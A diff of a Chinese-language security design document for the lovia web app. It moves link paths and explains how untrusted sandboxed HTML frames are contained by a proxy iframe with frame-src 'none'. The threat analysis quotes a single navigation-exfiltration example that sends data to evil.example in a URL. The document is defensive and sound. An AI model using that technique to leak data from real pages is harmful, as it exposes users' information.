@@ -25,7 +25,7 @@
 
 ### 1.1 为什么今天需要整页 CSP
 
-不可信页面有两处：`html` 组件（[html.js:179](../../lovia/web/static/js/html.js#L179)）和文件面板对 HTML 文件的预览（[files.js:957](../../lovia/web/static/js/files.js#L957)）。两者都是 `sandbox="allow-scripts"` 的 srcdoc 框架：不透明源，拿不到 cookie、存储和父页面 DOM。`html` 组件的 srcdoc 还以 `FRAME_CSP`（`default-src 'none'` 等）开头，挡住了 `fetch` 和子资源。
+不可信页面有两处：`html` 组件（[html.js:179](../../lovia/web/static/js/render/html.js#L179)）和文件面板对 HTML 文件的预览（[files.js:957](../../lovia/web/static/js/files/files.js#L957)）。两者都是 `sandbox="allow-scripts"` 的 srcdoc 框架：不透明源，拿不到 cookie、存储和父页面 DOM。`html` 组件的 srcdoc 还以 `FRAME_CSP`（`default-src 'none'` 等）开头，挡住了 `fetch` 和子资源。
 
 剩下的一条路是**导航**：CSP 没有约束“文档导航自己”的指令（`navigate-to` 已从规范中移除）。页面执行 `location = "https://evil.example/?d=…"`，数据就随 URL 离开。框架的导航受**嵌入它的文档**的 `frame-src` 约束，所以 lovia 在聊天页上设了 `frame-src 'none'`（[web-html-component.md](web-html-component.md) 的 spike 已验证；srcdoc 框架本身不受 `frame-src` 限制，照常加载）。
 
@@ -65,7 +65,7 @@ B 是在症状层面加旋钮：它把一个安全取舍交给部署方，而且
 
 - **代理的策略不收紧内层**：内层的 `data:` 图片照常加载（内层会继承代理的策略容器，所以代理只放 `frame-src 'none'` 一条，不放 `default-src`）。
 - **消息转发正常**：内层 `parent.postMessage` → 代理按 `event.source` 校验后转发 → 父页面按 `event.source === 代理.contentWindow` 校验。
-- **发送检查不变**：在内层真实点击后，父页面看到 `document.activeElement === 代理框架`、`navigator.userActivation.isActive === true`；没有点击时由定时器发出的消息，两者都是 `false`。与今天单层时的结果相同，所以 [html.js](../../lovia/web/static/js/html.js) 里“焦点在框架内 + `ctx.send` 的用户激活”这道检查无需改动，只是比较对象从内层框架换成代理框架。
+- **发送检查不变**：在内层真实点击后，父页面看到 `document.activeElement === 代理框架`、`navigator.userActivation.isActive === true`；没有点击时由定时器发出的消息，两者都是 `false`。与今天单层时的结果相同，所以 [html.js](../../lovia/web/static/js/render/html.js) 里“焦点在框架内 + `ctx.send` 的用户激活”这道检查无需改动，只是比较对象从内层框架换成代理框架。
 - **部署方的跨源 iframe** 在两种结构下都正常加载（父页面没有 CSP）。
 
 实验脚本放在本 PR 描述里，便于复现。
@@ -122,8 +122,8 @@ export function proxyDoc(doc, title) → string   // 纯函数，供单测
 
 ### 4.4 其余防线不变
 
-- Markdown 经 DOMPurify 净化，默认去掉 `<iframe>`（[util.js:42](../../lovia/web/static/js/util.js#L42)），模型回复里写 iframe 不会生效；
-- Mermaid 以 `securityLevel: 'strict'` 渲染（[diagrams.js:27](../../lovia/web/static/js/diagrams.js#L27)），不产生框架；
+- Markdown 经 DOMPurify 净化，默认去掉 `<iframe>`（[util.js:42](../../lovia/web/static/js/core/util.js#L42)），模型回复里写 iframe 不会生效；
+- Mermaid 以 `securityLevel: 'strict'` 渲染（[diagrams.js:27](../../lovia/web/static/js/render/diagrams.js#L27)），不产生框架；
 - PDF 预览用 `<embed>`，受 `object-src` 而非 `frame-src` 约束，去掉整页 CSP 前后行为相同；
 - 扩展脚本和模板 block 是部署方的代码，本来就受信任。
 
@@ -148,7 +148,7 @@ export function proxyDoc(doc, title) → string   // 纯函数，供单测
 
 一个 PR：
 
-1. 新增 `static/js/sandbox.js`；`html.js`、`files.js` 改用它；更新 `html.js` 顶部注释。
+1. 新增 `static/js/render/sandbox.js`；`html.js`、`files.js` 改用它；更新 `html.js` 顶部注释。
 2. `ui.py` 删除 CSP 响应头。
 3. 测试：
    - `tests/web/js/sandbox.test.mjs`：代理文档里 `frame-src 'none'` 出现在内层 iframe 之前；内层文档中的 `"`、`&` 等无法跳出 `srcdoc` 属性；代理只转发来自内层窗口的消息；
